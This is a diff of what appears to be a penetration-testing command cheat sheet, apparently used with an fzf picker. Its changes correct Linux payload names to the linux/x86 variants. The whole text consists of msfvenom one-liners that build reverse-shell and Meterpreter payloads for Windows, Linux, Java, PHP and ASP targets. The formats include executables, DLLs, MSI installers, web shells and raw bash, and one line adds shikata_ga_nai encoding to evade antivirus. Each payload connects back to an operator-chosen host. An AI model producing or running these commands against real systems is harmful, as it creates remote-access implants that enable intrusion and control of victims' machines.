@@ -12,7 +12,7 @@ msfv -p windows/x64/meterpreter/reverse_https LHOST="$(fzf-ip)" LPORT="$(fzf-lpo
 msfv -p windows/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -e x86/shikata_ga_nai -i 5 -f exe -o payload.exe
 msfv -p windows/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f exe -o payload.exe
 msfv -p windows/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f powershell -o payload.ps1
-msfv -p linux/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f elf -o payload.elf
+msfv -p linux/x86/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f elf -o payload.elf
 msfv -p java/jsp_shell_reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f war -o shell.war
 msfv -p php/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f raw -o shell.php
 msfv -p cmd/unix/reverse_bash LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f raw
@@ -35,7 +35,7 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport
 msfvenom -p windows/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f asp -o shell.asp
 msfvenom -p windows/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f aspx -o shell.aspx
 msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f elf -o shell.elf
-msfvenom -p linux/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f elf -o shell.elf
+msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f elf -o shell.elf
 msfvenom -p windows/x64/exec cmd="$COMMAND" -f dll -o payload.dll
 msfvenom -p java/jsp_shell_reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f war -o shell.war
 msfvenom -p java/jsp_shell_reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f raw -o shell.jsp
@@ -43,7 +43,7 @@ msfvenom -p php/meterpreter/reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -
 msfvenom -p php/reverse_php LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -o shell.php
 msfvenom -p cmd/unix/reverse_bash LHOST="$(fzf-ip)" LPORT="$(fzf-lport)"
 msfvenom -p linux/x64/shell_reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f elf -o shell.elf
-msfvenom -p linux/shell_reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f elf -o shell.elf
+msfvenom -p linux/x86/shell_reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f elf -o shell.elf
 msfvenom -p windows/x64/shell_reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f dll -o shell.dll
 msfvenom -p windows/x64/shell_reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f msi -o shell.msi
 msfvenom -p windows/x64/shell_reverse_tcp LHOST="$(fzf-ip)" LPORT="$(fzf-lport)" -f exe -o shell.exe
